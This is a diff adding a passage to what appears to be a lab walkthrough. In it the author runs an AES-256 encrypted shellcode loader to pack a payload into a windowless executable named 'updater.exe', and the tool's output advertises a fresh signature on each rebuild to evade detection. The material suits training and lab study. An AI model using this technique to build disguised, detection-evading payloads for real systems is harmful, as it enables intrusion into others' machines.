@@ -168,3 +168,28 @@ Now i have the shellcode ill use this tool to pack the shellcode into an exe the
 
 This tool should work as its made more recently than the labs release 
 
+```python
+❯❯❯ python3 kairos_evader.py --payload ../http.x64.bin --exe updater.exe   
+
+Kairos Evader - AES-256 Encrypted Shellcode Loader
+Author: Tyler Ramsbey
+https://kairos-sec.com
+
+  [*] Shellcode size: 84,479 bytes
+  [*] Encrypted size: 84,480 bytes
+  [*] AES-256 Key:    a5794d34acaab96e1cbd025b6ae88e38f5df4b81b5c9dad224d55863824b43f1
+  [*] IV:             10cb43c2e5a87ad5e02da8d39f530797
+  [*] Converting encrypted payload to object file...
+  [*] Compiling updater.exe (EXE)...
+
+  [+] Success! Built updater.exe (217,133 bytes)
+  [+] Format: EXE
+  [+] Architecture: x64
+  [+] Subsystem: windows (no console)
+  [+] Unique binary — rebuild anytime for a fresh signature
+```
+
+Ill setup a virtual environment then install the requirements and run the tool to get the exe
+
+
+
